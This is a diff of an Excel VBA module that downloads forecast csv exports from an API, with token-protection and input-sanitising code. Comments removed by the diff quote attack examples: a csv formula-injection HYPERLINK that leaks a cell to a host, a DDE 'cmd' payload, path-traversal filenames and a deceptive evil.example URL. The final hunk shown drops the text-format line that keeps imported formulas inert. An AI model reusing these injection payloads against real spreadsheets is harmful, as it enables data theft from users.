@@ -2,29 +2,18 @@ Attribute VB_Name = "modGmwoExport"
 Option Explicit
 
 '==============================================================================
-' GMWO export - all seven modules merged into one, for hand-import.
+' GMWO export - the code behind GMWO-Export.xlsm, as a single module.
 '
-' GENERATED FILE. Do not edit. Edit src\*.bas in the gmwo-vba-export repo and
-' re-run build-single-module.ps1.
-'
-' Import this into a macro-enabled workbook built from that repo, then press
-' Check this workbook on the Config sheet: it runs the file's own self-tests
-' and will say whether the import worked.
-'
-' Two mechanical changes from the seven-module source: cross-module qualifiers
-' are dropped, since the module names no longer exist, and every module-level
-' declaration is hoisted above the procedures, because VBA requires that.
-' Comments still cite the original file and line, e.g. modConfig.bas:208.
+' Import this into GMWO-Export.xlsx (see the README), then press
+' Check this workbook on the Config sheet to confirm that it worked.
 '==============================================================================
 
-'--- declarations from modConfig.bas -----------------------------------------
 
 '==============================================================================
 ' modConfig - reads everything the export needs out of worksheet cells.
 '
-' Nothing else in the project knows a cell address: the Config sheet exposes
-' named ranges (cfg_*) and the Selection sheet exposes tables (tbl*), so the
-' layout can be rearranged without touching code.
+' Settings are found by named range (cfg_*) on the Config sheet and by table name
+' (tbl*) on the Selection sheet, not by cell address.
 '==============================================================================
 
 Public Const SHEET_CONFIG As String = "Config"
@@ -32,35 +21,22 @@ Public Const SHEET_SELECTION As String = "Selection"
 Public Const SHEET_DATA As String = "Data"
 Public Const SHEET_LOG As String = "Log"
 
-'--- Named-range access -------------------------------------------------------
-
-' Value of a cfg_* named range as trimmed text ("" when blank).
-
-'--- declarations from modJson.bas -------------------------------------------
 
 '==============================================================================
-' modJson - deliberately minimal JSON support.
+' modJson - minimal JSON support, to avoid depending on a JSON library.
 '
-' This workbook never needs a JSON object model. All *data* arrives as csv; the
-' only JSON it touches is the operation envelope, from which it reads five
-' scalar fields (Id, Status, DownloadUrl, Filename, FailureReason). So instead
-' of taking a dependency on a JSON library, JsonScalar pulls "key": <scalar>
-' out of a response with a regular expression, and JsonEscape makes cell values
-' safe to concatenate into a request body.
+' Export data arrives as csv. JSON is only used for request bodies and for a few
+' simple fields in the API's responses.
 '
-' Consequence to be aware of: JsonScalar returns the FIRST match anywhere in the
-' document, with no notion of nesting. See the comments at each call site in
-' modExport, and the deliberate test in 
+' JsonScalar returns the FIRST match anywhere in the document and ignores nesting.
 '==============================================================================
 
-
-'--- declarations from modHttp.bas -------------------------------------------
 
 '==============================================================================
 ' modHttp - authenticated HTTP against the GMWO API.
 '
-' Uses WinHttp late-bound, so there is no project reference to add and the same
-' file works on 32- and 64-bit Office.
+' Uses WinHttp, which is part of Windows, so nothing needs installing. Works on 32- and
+' 64-bit Office.
 '==============================================================================
 
 #If VBA7 Then
@@ -72,20 +48,12 @@ Public Const SHEET_LOG As String = "Log"
 Private Const MAX_ATTEMPTS As Long = 4
 
 Public Type HttpResult
-    Status As Long              ' 0 means the request never reached the server
+    Status As Long              ' 0 means no response was received
     Body As String
     ErrorText As String
     RetryAfter As Double        ' seconds, from the Retry-After header; 0 when absent
 End Type
 
-' GET/POST with the bearer token attached, retrying throttling and server errors.
-'
-' Three things are retried and nothing else: 429, any 5xx, and a request that never
-' reached the server. Anything else - including every 4xx other than 429 - is the
-' answer and comes straight back, because retrying it would only repeat a request the
-' server has already rejected on its merits.
-
-'--- declarations from modExport.bas -----------------------------------------
 
 '==============================================================================
 ' modExport - the export flow itself.
@@ -94,83 +62,52 @@ End Type
 '   GET  /v1/operations/{id}/await    -> repeat until it stops being in progress
 '   GET  {artifact DownloadUrl}       -> the generated csv
 '
-' This mirrors export/export.ipynb in the gmwo-api-examples repo, minus the
-' /resources tree-walk that finds the newest release: the forecast path is a
-' cell instead, which keeps JSON handling down to a handful of scalar reads.
+' Does the same as export/export.ipynb in the gmwo-api-examples repo, except that the
+' forecast path is typed into a cell instead of looking up the newest release.
 '==============================================================================
 
 Private Const MAX_WAIT_SECONDS As Long = 900     ' 15 minutes before giving up on an operation
 
-'--- Request body -------------------------------------------------------------
-
-' usedSeriesTable comes back True when the selection came from tblSeries rather than
-' from the three lists. Only the wording of what the user is told depends on it - the
-' request is the same either way - but the two are mutually exclusive and a client who
-' has filled in both needs to be told which one they are actually getting.
-
-'--- declarations from modImport.bas -----------------------------------------
 
 '==============================================================================
 ' modImport - loads the downloaded csv into the Data sheet.
 '
-' Workbooks.Open is deliberately NOT used here. It applies the machine's locale
-' when reading numbers, so the same file loads differently on a UK and a German
-' install, and it has no reliable way to be told otherwise.
-'
-' The import is followed by NeutraliseFormulas. Excel's text import treats a field
-' beginning "=", "+" or "@" as a formula, so csv content would otherwise arrive as
-' live formulas rather than as data - see the comment on that procedure.
+' Uses a text import rather than Workbooks.Open, so that the number separators can be
+' set explicitly and do not depend on the machine's regional settings.
 '==============================================================================
 
-' hasHeaderRow says whether the first line of the file is column headings, and only
-' decides how row 1 is presented - see the tidy-up at the end. The caller knows,
-' because it chose the format that produced the file: FormatHasHeaderRow.
-' It defaults to True, which is right for every format but Classic_h.
-
-'--- declarations from modUi.bas ---------------------------------------------
 
 '==============================================================================
 ' modUi - button entry points, progress reporting and the Log sheet.
 '
-' Excel is single threaded, so it is unresponsive while a request is in flight.
-' The status bar is the trade-off taken here rather than asynchronous calls.
+' Excel does not respond while a request is running, so progress is shown in the
+' status bar.
 '==============================================================================
 
-'--- Buttons ------------------------------------------------------------------
-'
-' Both buttons run the same shape: log a header, call a flow function that returns
-' Boolean and fills a message ByRef, then report. That shape lives once in Finish
-' and ReportUnexpected below, so the wording a client reads exists in one place.
-
-
-'--- declarations from modSelfTest.bas ---------------------------------------
 
 '==============================================================================
-' modSelfTest - checks that run with no access token and no network.
+' modSelfTest - the workbook's checks on itself, run by the "Check my selections" and
+' "Check this workbook" buttons.
 '
-' Between them they cover everything except the calls themselves: the request
-' body built from the real sheet contents, and field extraction applied to real
-' GMWO responses. Results go to the Log sheet.
-'
-' SelfTest_RunAllQuiet is the same checks with no dialogs, for build-workbook.ps1.
+' The checks need no access token or network connection. Results go to the Log sheet.
+' Functions ending in "Quiet" show no messages.
 '==============================================================================
-
-'--- Interactive entry points -------------------------------------------------
-
 
 
 '=============================================================================
-' modConfig.bas
+' modConfig
 '=============================================================================
 
+
+'--- Named-range access -------------------------------------------------------
+
+' Value of a cfg_* named range as trimmed text ("" when blank).
 Public Function CfgValue(ByVal rangeName As String) As String
     Dim target As Range
     Dim v As Variant
 
     Set target = NamedRange(rangeName)
     If target Is Nothing Then
-        ' User-facing: a client cannot act on the named range being gone, so this
-        ' says what to do rather than what broke.
         Err.Raise vbObjectError + 513, "CfgValue", _
             "This workbook is missing one of its settings cells, so it cannot run." & vbLf & vbLf & _
             "Please ask whoever sent you this file for a fresh copy. (Missing: " & rangeName & ")"
@@ -186,15 +123,8 @@ Public Function CfgValue(ByVal rangeName As String) As String
     End If
 End Function
 
-' Writes a cfg_* cell. Returns False when the write did not land.
-'
-' Verified by reading back rather than by trusting the assignment, because the three
-' ways it can fail do not look alike: a missing name and a broken one (#REF! after a
-' deleted row) both leave NamedRange returning Nothing, while a cell a client has
-' protected raises instead. One read-back covers all three.
-'
-' ClearToken is why this returns anything at all. A button that tells a client their
-' access token is gone when it is still in the file is worse than no button.
+' Writes a cfg_* cell and reads it back. Returns False when the value did not change,
+' for example because the name is missing or the cell is protected.
 Public Function SetCfgValue(ByVal rangeName As String, ByVal value As String) As Boolean
     Dim target As Range
 
@@ -254,10 +184,6 @@ Public Function FindTable(ByVal tableName As String) As ListObject
 End Function
 
 ' One column of a table, or Nothing when the table has no column of that name.
-' ListObject.ListColumns raises rather than returning Nothing for a name that is not
-' there, so the guarded lookup lives here instead of at each caller. Both callers
-' treat a missing column as "no value", never as an error: a client may reasonably
-' delete a column they are not using.
 Private Function FindColumn(ByVal lo As ListObject, ByVal columnName As String) As ListColumn
     On Error Resume Next
     Set FindColumn = lo.ListColumns(columnName)
@@ -288,9 +214,8 @@ Public Function TableColumn(ByVal tableName As String, ByVal columnName As Strin
     Next cell
 End Function
 
-' Transformation is chosen on the Selection sheet rather than the Config sheet,
-' because more than one can be picked at a time. This is the first of them, used
-' when a tblSeries row leaves its own Transformation cell blank.
+' The first transformation listed on the Selection sheet. Used when a tblSeries row
+' leaves its own Transformation cell blank.
 Public Function DefaultTransformation() As String
     Dim transformations As Collection
     Set transformations = TableColumn("tblTransformations", "Transformation")
@@ -325,8 +250,7 @@ Public Function ValidateConfig() As String
 
     Set problems = New Collection
 
-    ' Every message names the box on the Config sheet by the label next to it, not
-    ' by its cfg_ range name: the label is what the person reading this can see.
+    ' Messages use the labels shown on the Config sheet, not the cfg_ range names.
     If Len(CfgBaseUrl()) = 0 Then
         problems.Add "The API base URL box is empty. It should say https://model.oxfordeconomics.com/api"
     ElseIf Not IsHttpsUrl(CfgBaseUrl()) Then
@@ -364,14 +288,8 @@ End Function
 
 '--- Misc ---------------------------------------------------------------------
 
-' Filenames come from the API and include the forecast name, which can contain
-' characters Windows will not accept in a path.
-'
-' This is also the only thing standing between a value in the API's response and a
-' file written to the client's disk, so it is treated as untrusted input rather
-' than as a tidy-up. Stripping the separators and the colon is what keeps the write
-' inside the output folder: "..\..\evil.csv" and "C:\Windows\evil.csv" both come
-' out as an ordinary name in the folder the user chose.
+' Makes a filename from the API safe to save. Replacing path separators and colons
+' keeps the file inside the output folder, even for a name like "..\..\evil.csv".
 Public Function SafeFileName(ByVal fileName As String) As String
     Dim illegal As Variant
     Dim i As Long
@@ -385,19 +303,16 @@ Public Function SafeFileName(ByVal fileName As String) As String
 
     If Len(s) = 0 Then s = "gmwo-export.csv"
 
-    ' The extension is forced, not trusted. An export artifact is always a csv - the
-    ' API reports it as "text/csv" and modImport parses it as one - so a response
-    ' naming anything else is either a mistake or an attempt to have this workbook
-    ' put a differently-typed file on a client's machine. Appending rather than
-    ' replacing keeps the original name visible in the log and in the folder.
+    ' Exports are always csv, so never save under another extension (e.g. .exe).
     If Len(s) < 5 Or StrComp(Right$(s, 4), ".csv", vbTextCompare) <> 0 Then s = s & ".csv"
 
     SafeFileName = s
 End Function
 
 '=============================================================================
-' modJson.bas
+' modJson
 '=============================================================================
+
 
 Private Function ScalarRegex(ByVal key As String) As Object
     Dim re As Object
@@ -476,9 +391,12 @@ Public Function JsonEscape(ByVal value As String) As String
 End Function
 
 '=============================================================================
-' modHttp.bas
+' modHttp
 '=============================================================================
 
+
+' Sends a request with the access token attached. Retries on 429, any 5xx, and when no
+' response was received. Any other status is returned straight away.
 Public Function HttpSend(ByVal method As String, ByVal url As String, _
                          Optional ByVal body As String = "") As HttpResult
     Dim res As HttpResult
@@ -490,9 +408,7 @@ Public Function HttpSend(ByVal method As String, ByVal url As String, _
         Attempt_ method, url, body, res
 
         If res.Status = 429 Then
-            ' Enqueuing an operation is rate limited more tightly than other
-            ' calls - see "Throttling" in the API guide. Retry-After is honoured
-            ' when the server sends one; this is the only case that has one.
+            ' See "Throttling" in the API guide.
             waitSeconds = res.RetryAfter
             If waitSeconds <= 0 Then waitSeconds = Backoff(attempt)
             reason = "HTTP 429 (throttled)"
@@ -516,28 +432,16 @@ Public Function HttpSend(ByVal method As String, ByVal url As String, _
     HttpSend = res
 End Function
 
-' Creates a request with the access token attached. This is the ONE place in the
-' project that attaches the token to anything, so it is the one place to read when
-' asking where the token can end up: the two callers below are the whole answer.
+' Creates a request with the access token attached. This is the only place the token is
+' added to a request.
 '
-' receiveTimeoutMs is per caller because the two genuinely differ, and it MUST stay
-' comfortably above 60s. /operations/{id}/await deliberately holds the connection
-' open for up to a minute before replying, and WinHttp's 30s default would abort it:
-' the symptom is an intermittent "operation timed out" that looks like an API fault
-' but is purely local.
-Private Function OpenRequest(ByVal method As String, ByVal url As String, _
-                             ByVal receiveTimeoutMs As Long) As Object
+' Keep receiveTimeoutMs well above 60 seconds: /operations/{id}/await can hold the
+' connection open for up to a minute before replying.
+Public Function OpenRequest(ByVal method As String, ByVal url As String, _
+                            ByVal receiveTimeoutMs As Long) As Object
     Dim http As Object
 
-    ' Because this is the one place the token is attached, it is also the right place
-    ' to make "the token never crosses an unencrypted connection" true by construction
-    ' rather than by every caller remembering to check.
-    '
-    ' It should be unreachable: ValidateConfig and CheckToken refuse a non-https base
-    ' url before any request is built, and the download guard below refuses the
-    ' artifact url. All three say something a client can act on, which this raise does
-    ' not - reaching here means a path was added that skipped them, and failing closed
-    ' with an ugly message beats sending the token in clear text.
+    ' A last safeguard. Callers check for https first and show a friendlier message.
     If Not IsHttpsUrl(url) Then
         Err.Raise vbObjectError + 514, "OpenRequest", _
             "Refusing to send the access token to a non-https address: " & Left$(url, 300)
@@ -545,6 +449,7 @@ Private Function OpenRequest(ByVal method As String, ByVal url As String, _
 
     Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
     http.SetTimeouts 0, 60000, 60000, receiveTimeoutMs      ' Resolve, Connect, Send, Receive - ms
+    http.Option(6) = False      ' EnableRedirects: a redirect could send the token to another host
     http.Open method, url, False
     http.SetRequestHeader "Authorization", "Bearer " & CfgValue("cfg_AccessToken")
 
@@ -583,23 +488,12 @@ Failed:
 End Sub
 
 ' True only for an absolute https url.
-'
-' Separate from the origin comparison below, and not foldable into it, because that
-' comparison measures the artifact url *against cfg_BaseUrl*: if the base itself were
-' http then an http artifact url would match it exactly and the guard would report all
-' clear while the token crossed the network in clear text. The scheme has to be
-' checked against a constant, not against the base.
-'
-' Public so modSelfTest can pin it, same reason as UrlOrigin below.
 Public Function IsHttpsUrl(ByVal url As String) As Boolean
     IsHttpsUrl = (StrComp(Left$(Trim$(url), 8), "https://", vbTextCompare) = 0)
 End Function
 
 ' Scheme + host + port of a url, lowercased, with the path removed. "" when the
-' string is not an absolute http-style url.
-'
-' Public only so modSelfTest can pin its behaviour - the download guard below is a
-' security check, and an untested security check is not worth much.
+' string is not an absolute url.
 Public Function UrlOrigin(ByVal url As String) As String
     Dim s As String
     Dim afterScheme As Long
@@ -626,22 +520,11 @@ Public Function HttpDownloadToFile(ByVal url As String, ByVal filePath As String
     Dim expected As String
     Dim actual As String
 
-    ' This request carries the access token, and unlike every other call its url
-    ' comes out of the API's own response rather than the Config sheet. So check it
-    ' points back where we called, and refuse rather than send the token elsewhere.
+    ' This url comes from the API's response and the request carries the access token,
+    ' so refuse any address that is not https on the same host as the base url.
     '
-    ' Compared as a whole scheme+host+port string and NOT as a prefix, because
-    ' "https://model.oxfordeconomics.com@evil.example/x" starts with the expected
-    ' host while actually addressing evil.example. Exact equality also rejects a
-    ' downgrade to plain http, since the scheme is part of what is compared.
-    '
-    ' The strictness costs one thing: an explicit ":443" would not match a base url
-    ' without one. Nothing observed from this API does that, and a loud refusal is
-    ' the right way to fail if it ever changes.
-    '
-    ' The https test is deliberately not part of the equality: matching the base is
-    ' not enough when the base itself is what was tampered with, and an http base
-    ' against an http artifact url matches perfectly.
+    ' Compare the whole origin, not a prefix: "https://model.oxfordeconomics.com@evil.example/x"
+    ' starts with the right host but goes to evil.example.
     expected = UrlOrigin(CfgBaseUrl())
     actual = UrlOrigin(url)
 
@@ -661,8 +544,7 @@ Public Function HttpDownloadToFile(ByVal url As String, ByVal filePath As String
 
     On Error GoTo Failed
 
-    ' Only now, past the origin check above, is the token attached. Generous receive
-    ' timeout: a wide selection can take a while to stream.
+    ' Long timeout, because a large export can take a while to download.
     Set http = OpenRequest("GET", url, 300000)
     http.Send
 
@@ -672,8 +554,6 @@ Public Function HttpDownloadToFile(ByVal url As String, ByVal filePath As String
         Exit Function
     End If
 
-    ' URLDownloadToFile cannot attach an Authorization header, so the response
-    ' body is streamed to disk instead of being held in a VBA string.
     Set stream = CreateObject("ADODB.Stream")
     stream.Type = 1                              ' adTypeBinary
     stream.Open
@@ -703,7 +583,7 @@ Private Function Backoff(ByVal attempt As Long) As Double
     Backoff = 2 ^ attempt
 End Function
 
-' Waits without freezing Excel harder than it already is.
+' Waits in short slices so Excel can still redraw.
 Public Sub SleepResponsive(ByVal seconds As Double)
     Dim slices As Long
     Dim i As Long
@@ -716,9 +596,14 @@ Public Sub SleepResponsive(ByVal seconds As Double)
 End Sub
 
 '=============================================================================
-' modExport.bas
+' modExport
 '=============================================================================
 
+
+'--- Request body -------------------------------------------------------------
+
+' Builds the JSON body for the export request. usedSeriesTable comes back True when the
+' series came from tblSeries rather than the three lists, so the user can be told which.
 Public Function BuildRequestBody(ByRef seriesCount As Long, ByRef usedSeriesTable As Boolean) As String
     Dim s As String
     Dim formatName As String
@@ -730,8 +615,7 @@ Public Function BuildRequestBody(ByRef seriesCount As Long, ByRef usedSeriesTabl
 
     s = s & ",""SeriesSelection"":" & BuildSeriesSelection(seriesCount, usedSeriesTable)
 
-    ' Format and AnnualRollup are optional; send them only when they differ from
-    ' the API defaults, as the notebook's commented-out properties describe.
+    ' Format and AnnualRollup are only sent when they differ from the API defaults.
     formatName = CfgValue("cfg_Format")
     If Len(formatName) > 0 And StrComp(formatName, "Default", vbTextCompare) <> 0 Then
         s = s & ",""Format"":""" & JsonEscape(formatName) & """"
@@ -744,35 +628,19 @@ Public Function BuildRequestBody(ByRef seriesCount As Long, ByRef usedSeriesTabl
     BuildRequestBody = s & "}"
 End Function
 
-' Whether the csv a format produces starts with a row of column headings.
-'
-' Six of the seven do. Classic_h is the Model software's Vars By Row layout, where
-' the first line is already a series, so modImport must not bold and freeze it -
-' that labels data as a heading. Public so the self-test can pin the mapping.
-'
-' Anything unrecognised is treated as having headings: a client can type into the
-' Output format box, and the API may grow formats this workbook has never heard of.
-' Being wrong that way leaves a bold first row, which is the milder mistake.
+' Whether the csv starts with a row of column headings. Every known format does except
+' Classic_h, whose first line is already data. Unknown formats are assumed to have one.
 Public Function FormatHasHeaderRow(ByVal formatName As String) As Boolean
     FormatHasHeaderRow = (StrComp(Trim$(formatName), "Classic_h", vbTextCompare) <> 0)
 End Function
 
-' Labels the operation so this workbook's runs are identifiable in the operation
-' history, rather than appearing as one unnamed job among others. Carries a
-' timestamp, so BuildRequestBody is deliberately not byte-for-byte repeatable -
-' don't write a test that pins the whole body.
+' Names the operation so this workbook's runs can be found in the operation history.
 Private Function OperationName() As String
     OperationName = ThisWorkbook.Name & " " & Format$(Now, "yyyy-mm-dd hh:nn:ss")
 End Function
 
-' tblSeries wins when it has rows, so a user can give individual series their own
-' transformation; otherwise indicators x locations, as in the notebook.
-'
-' The two are alternatives, never a sum, and this is the only place that decides
-' between them. usedSeriesTable reports which way it went, so that what a client is
-' told matches what was actually sent - "rows" means rows FromSeriesTable could use,
-' i.e. with both an Indicator and a Location, which is why the flag is set from
-' seriesCount rather than from the table having body cells in it.
+' Uses tblSeries if any row has both an Indicator and a Location, otherwise every
+' combination of the three lists. The two are never added together.
 Public Function BuildSeriesSelection(ByRef seriesCount As Long, ByRef usedSeriesTable As Boolean) As String
     Dim explicitTable As ListObject
 
@@ -793,10 +661,7 @@ Public Function BuildSeriesSelection(ByRef seriesCount As Long, ByRef usedSeries
     BuildSeriesSelection = FromCrossProduct(seriesCount)
 End Function
 
-' Indicators x locations x transformations. Transformations are a list rather
-' than a single setting, so one export can carry several of them: the API takes
-' Transformation per item of SeriesSelection, and the same indicator+location may
-' legitimately appear more than once with different transformations.
+' Every indicator x location x transformation from the three lists.
 Private Function FromCrossProduct(ByRef seriesCount As Long) As String
     Dim indicators As Collection
     Dim locations As Collection
@@ -816,8 +681,7 @@ Private Function FromCrossProduct(ByRef seriesCount As Long) As String
         Exit Function
     End If
 
-    ' Collected into an array and joined once. Repeated "s = s & ..." is
-    ' quadratic in VBA and gets slow around a few thousand series.
+    ' Join an array once: repeated "s = s & ..." is slow for thousands of series.
     ReDim parts(1 To seriesCount)
     For i = 1 To indicators.Count
         For j = 1 To locations.Count
@@ -832,6 +696,7 @@ Private Function FromCrossProduct(ByRef seriesCount As Long) As String
     FromCrossProduct = "[" & Join(parts, ",") & "]"
 End Function
 
+' One series per row of tblSeries, skipping rows with no Indicator or Location.
 Private Function FromSeriesTable(ByVal lo As ListObject, ByRef seriesCount As Long) As String
     Dim parts() As String
     Dim rowCount As Long, r As Long, n As Long
@@ -876,7 +741,7 @@ Private Function SeriesJson(ByVal indicator As String, ByVal location As String,
         s = s & ",""Transformation"":""" & JsonEscape(transformation) & """"
     End If
 
-    ' ValueType defaults to Variable server-side.
+    ' Variable is the API's default ValueType, so it does not need sending.
     If Len(valueType) > 0 And StrComp(valueType, "Variable", vbTextCompare) <> 0 Then
         s = s & ",""ValueType"":""" & JsonEscape(valueType) & """"
     End If
@@ -915,8 +780,6 @@ Public Function RunExportFlow(ByRef resultMessage As String) As Boolean
         Exit Function
     End If
 
-    ' Which block the series came from goes in the log rather than in the dialog: it
-    ' is the first thing to check when a client says they exported the wrong things.
     LogLine "Exporting " & seriesCount & " series from " & CfgValue("cfg_ForecastPath") & _
                   " (" & CfgValue("cfg_From") & " to " & CfgValue("cfg_To") & _
                   ", " & IIf(usedSeriesTable, "exact combinations table", "three lists") & ")"
@@ -930,10 +793,8 @@ Public Function RunExportFlow(ByRef resultMessage As String) As Boolean
         Exit Function
     End If
 
-    ' On the POST response Artifacts and Resources are both empty, so the first
-    ' "Id" in the payload is the operation id. Capture it HERE and nowhere else:
-    ' JsonScalar has no notion of nesting, and on an await response the first
-    ' "Id" belongs to Artifacts[0].
+    ' Only read the operation id from this response. JsonScalar returns the first "Id"
+    ' it finds, and in an /await response that is the artifact's id.
     operationId = JsonScalar(res.Body, "Id")
     operationStatus = JsonScalar(res.Body, "Status")
 
@@ -949,8 +810,8 @@ Public Function RunExportFlow(ByRef resultMessage As String) As Boolean
     LogLine "Operation " & operationId & " queued"
 
     '-- Wait -----------------------------------------------------------------
-    ' /await answers as soon as the operation finishes, or after about a minute,
-    ' whichever comes first - so this loop normally runs once or twice.
+    ' /await replies when the operation finishes, or after about a minute if it has not,
+    ' so this loop does not need its own delay.
     startedAt = Now
     Do While StrComp(operationStatus, "Queued", vbTextCompare) = 0 Or StrComp(operationStatus, "InProgress", vbTextCompare) = 0
         If DateDiff("s", startedAt, Now) > MAX_WAIT_SECONDS Then
@@ -989,8 +850,7 @@ Public Function RunExportFlow(ByRef resultMessage As String) As Boolean
     End If
 
     '-- Download -------------------------------------------------------------
-    ' An export produces exactly one artifact, so the first DownloadUrl and
-    ' Filename in the response belong to the generated csv.
+    ' An export produces one artifact, so the first DownloadUrl and Filename are the csv's.
     downloadUrl = JsonScalar(res.Body, "DownloadUrl")
     fileName = JsonScalar(res.Body, "Filename")
 
@@ -1025,16 +885,10 @@ End Function
 
 '--- Token check --------------------------------------------------------------
 
-' GET /v1/users/me - the cheapest authenticated call the API has, so it answers
-' "is this token any good?" without enqueuing anything.
+' Checks the access token by calling GET /v1/users/me, which does not start an export.
 '
-' Nothing is read out of the body on purpose. The response is a PersonUser: the
-' user's own Id/Code/Name plus a nested Organization carrying an Id/Code/Name of
-' its own. JsonScalar is flat, and this API serialises nested objects *before*
-' the properties of the type that contains them - the same quirk pinned in
-' modSelfTest for the operation Id - so "Name" would most likely return the
-' organisation, not the person. The status code is the answer; the body goes to
-' the Log sheet for anyone who wants to read it.
+' On success only the status code is logged, because the body holds the user's account
+' details. On failure the body is logged too, because it explains the error.
 Public Function CheckToken(ByRef resultMessage As String) As Boolean
     Dim res As HttpResult
 
@@ -1051,9 +905,7 @@ Public Function CheckToken(ByRef resultMessage As String) As Boolean
         Exit Function
     End If
 
-    ' Checked here as well as in ValidateConfig because this button is the one entry
-    ' point that does not go through it, and it is the button that exists to send the
-    ' token somewhere.
+    ' Checked here because the Test token button does not go through ValidateConfig.
     If Not IsHttpsUrl(CfgBaseUrl()) Then
         resultMessage = "The API base URL box on the " & SHEET_CONFIG & " sheet does not " & _
                         "start with https://, so your token was not sent." & vbLf & vbLf & _
@@ -1063,21 +915,21 @@ Public Function CheckToken(ByRef resultMessage As String) As Boolean
 
     Status "Checking the access token..."
     res = HttpSend("GET", CfgBaseUrl() & "/v1/users/me")
-    LogLine "Token check: HTTP " & res.Status & " " & Left$(res.Body, 4000)
 
     If res.Status >= 200 And res.Status <= 299 Then
+        LogLine "Token check: HTTP " & res.Status
         resultMessage = "Your token works." & vbLf & vbLf & _
-                        "Oxford Economics accepted it. You are ready to run an export." & vbLf & vbLf & _
-                        "(Your account details came back too, and are on the " & SHEET_LOG & " sheet.)"
+                        "Oxford Economics accepted it. You are ready to run an export."
         CheckToken = True
         Exit Function
     End If
 
+    LogLine "Token check: HTTP " & res.Status & " " & Left$(res.Body, 4000)
     resultMessage = Describe("The token check", res, suggestTokenCheck:=False)
 End Function
 
-' suggestTokenCheck is off when the token check is itself what failed - see the call in
-' CheckToken. Everywhere else it is the right thing to advise.
+' Turns a failed response into a message for the user. CheckToken turns off
+' suggestTokenCheck, so nobody is told to press the button they have just pressed.
 Private Function Describe(ByVal what As String, ByRef res As HttpResult, _
                           Optional ByVal suggestTokenCheck As Boolean = True) As String
     If res.Status = 0 Then
@@ -1090,17 +942,13 @@ Private Function Describe(ByVal what As String, ByRef res As HttpResult, _
 
     Select Case res.Status
         Case 401, 403
-            ' Not "expired": GMWO tokens have no expiry, so a token that used to
-            ' work has been revoked or altered, and saying otherwise sends people
-            ' looking for the one cause that cannot happen.
+            ' Access tokens have no expiry date, so the message does not say "expired".
             Describe = "Oxford Economics did not accept your access token." & vbLf & vbLf & _
                        "Check the Access token box on the " & SHEET_CONFIG & " sheet. It may be " & _
                        "missing, or only partly pasted in, or it may have been switched off." & vbLf & vbLf & _
                        "Tokens do not run out on their own, so one that worked before has not simply " & _
                        "gone out of date."
 
-            ' Withheld when Test token is what produced this message: it would be
-            ' telling the client to press the button they have just pressed.
             If suggestTokenCheck Then _
                 Describe = Describe & vbLf & vbLf & "Press Test token to check the token by itself."
         Case 404
@@ -1114,18 +962,18 @@ Private Function Describe(ByVal what As String, ByRef res As HttpResult, _
                        "Oxford Economics replied with error code " & res.Status & "."
     End Select
 
-    ' Kept, but pushed to the bottom and labelled: it is the only clue when the
-    ' cause is something this workbook has no specific message for, and modUi
-    ' copies the whole message onto the Log sheet.
     If Len(Trim$(res.Body)) > 0 Then _
         Describe = Describe & vbLf & vbLf & "Technical detail (error code " & res.Status & "): " & _
                    Left$(Trim$(res.Body), 300)
 End Function
 
 '=============================================================================
-' modImport.bas
+' modImport
 '=============================================================================
 
+
+' Replaces the contents of the Data sheet with a csv file. hasHeaderRow only decides
+' whether row 1 is made bold and frozen.
 Public Sub ImportCsv(ByVal filePath As String, Optional ByVal hasHeaderRow As Boolean = True)
     Dim ws As Worksheet
     Dim qt As QueryTable
@@ -1142,16 +990,12 @@ Public Sub ImportCsv(ByVal filePath As String, Optional ByVal hasHeaderRow As Bo
         .TextFileSemicolonDelimiter = False
         .TextFileSpaceDelimiter = False
         .TextFileConsecutiveDelimiter = False
-        ' TextFileOtherDelimiter is deliberately left alone: it wants a single
-        ' character and raises 1004 if handed an empty string.
 
-        ' Several columns - Source, Source details - contain commas inside quoted
-        ' fields, so the text qualifier matters as much as the delimiter.
+        ' Some columns, such as Source details, contain commas inside quotes.
         .TextFileTextQualifier = xlTextQualifierDoubleQuote
         .TextFilePlatform = 65001                       ' UTF-8
 
-        ' Set these explicitly. Left alone, Excel uses the machine's regional
-        ' settings and a German or French install reads 108.4667 as 1084667.
+        ' Without these, a machine set to decimal commas reads 108.4667 as 1084667.
         .TextFileDecimalSeparator = "."
         .TextFileThousandsSeparator = ","
 
@@ -1161,24 +1005,17 @@ Public Sub ImportCsv(ByVal filePath As String, Optional ByVal hasHeaderRow As Bo
 
         .Refresh BackgroundQuery:=False
 
-        ' The values stay behind; only the live connection goes. Without this the
-        ' workbook keeps a query pointing at a file that may not exist next time.
+        ' Removes the link to the csv file. The imported values stay.
         .Delete
     End With
 
     NeutraliseFormulas ws
 
-    ' Default is one row per series and roughly 30 columns wide, so bolding and
-    ' freezing its headings earns its keep. Classic_h has no headings at all - its
-    ' first line is already a series - and doing this there dresses a row of data up
-    ' as a heading. ClearSheet has just cleared the formatting, so an earlier run's
-    ' bold row does not survive into a format that should not have one.
     If hasHeaderRow Then ws.Rows(1).Font.Bold = True
 
     Application.Goto ws.Range("A1"), True      ' activates the sheet too
     On Error Resume Next
-    ' Unfrozen either way: a previous run's frozen pane would otherwise sit across
-    ' the first row of data.
+    ' Clear any frozen pane left by a previous import.
     ActiveWindow.FreezePanes = False
     If hasHeaderRow Then
         ws.Range("A2").Select
@@ -1188,22 +1025,9 @@ Public Sub ImportCsv(ByVal filePath As String, Optional ByVal hasHeaderRow As Bo
     On Error GoTo 0
 End Sub
 
-' Turns every formula on the sheet back into the text it was imported from.
-'
-' The import above is Excel's own text import, and it parses a field beginning
-' "=", "+", "-" or "@" as a formula rather than storing it as text. That makes the
-' contents of the downloaded csv executable: "=HYPERLINK(""http://host/?""&A2,..)"
-' becomes a link that sends a cell of this workbook to whoever is asked to fetch
-' it, and "=cmd|'/c ..'!A1" is a DDE request. Current Excel blocks DDE by default,
-' but neither should be reaching a client's machine in the first place.
-'
-' modHttp already declines to trust the download *url* the API returns. This is the
-' same judgement applied to the response body.
-'
-' Nothing legitimate is lost: forecast data is numbers, dates and names, and none
-' of those arrive as formulas. Setting the cell to Text format first is what makes
-' the assignment inert - assigning "=1+1" to a General cell creates the formula
-' again.
+' Turns every formula on the sheet into plain text. Excel's text import treats fields
+' beginning with characters such as "=" as formulas, so a csv could otherwise run
+' formulas in the user's workbook. Forecast data never contains real ones.
 Private Sub NeutraliseFormulas(ByVal ws As Worksheet)
     Dim suspect As Range
     Dim cell As Range
@@ -1217,17 +1041,15 @@ Private Sub NeutraliseFormulas(ByVal ws As Worksheet)
 
     For Each cell In suspect.Cells
         imported = cell.Formula
-        cell.NumberFormat = "@"
